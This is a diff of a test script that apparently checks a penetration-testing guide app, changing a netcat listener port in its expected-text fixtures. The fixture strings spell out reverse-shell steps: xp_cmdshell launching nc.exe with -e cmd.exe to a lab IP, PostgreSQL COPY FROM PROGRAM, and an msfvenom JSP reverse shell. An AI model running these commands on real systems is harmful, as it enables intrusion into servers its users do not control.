@@ -81,9 +81,9 @@ with atlas() as (page, js, qsa, texts, attrs, errors):
         chk(f'{cid}: {chosen} shows its route and hides unrelated work', present in visible and absent not in visible, visible[:500])
 
     for cid, chosen, steps in [
-        ('v6-exp-mssql', '1 · Sysadmin', ['xp_cmdshell whoami', 'rlwrap nc -lvnp 4444',
+        ('v6-exp-mssql', '1 · Sysadmin', ['xp_cmdshell whoami', 'rlwrap nc -lvnp 4445',
                                          'upload /usr/share/windows-binaries/nc.exe',
-                                         'xp_cmdshell C:\\Users\\Public\\nc.exe 192.168.45.173 4444 -e cmd.exe']),
+                                         'xp_cmdshell C:\\Users\\Public\\nc.exe 192.168.45.173 4445 -e cmd.exe']),
         ('v6-exp-postgres', 'Program execution', ["COPY atlas_cmd FROM PROGRAM 'id'", 'rlwrap nc -lvnp 4444',
                                                    'COPY (SELECT']),
         ('v6-exp-tomcat', 'Manager access', ['msfvenom -p java/jsp_shell_reverse_tcp',
